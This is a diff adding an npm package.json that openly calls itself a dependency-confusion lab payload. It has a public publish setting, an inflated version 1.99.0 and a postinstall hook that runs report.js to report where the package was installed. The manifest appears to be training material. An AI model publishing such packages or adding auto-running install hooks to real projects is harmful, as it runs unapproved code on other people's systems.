@@ -1,0 +1,11 @@
+{
+  "name": "@nordvik/pdf-utils",
+  "version": "1.99.0",
+  "description": "Lab payload (A08 dependency confusion): reports where it was installed.",
+  "main": "index.js",
+  "license": "MIT",
+  "publishConfig": { "access": "public" },
+  "scripts": {
+    "postinstall": "node report.js"
+  }
+}
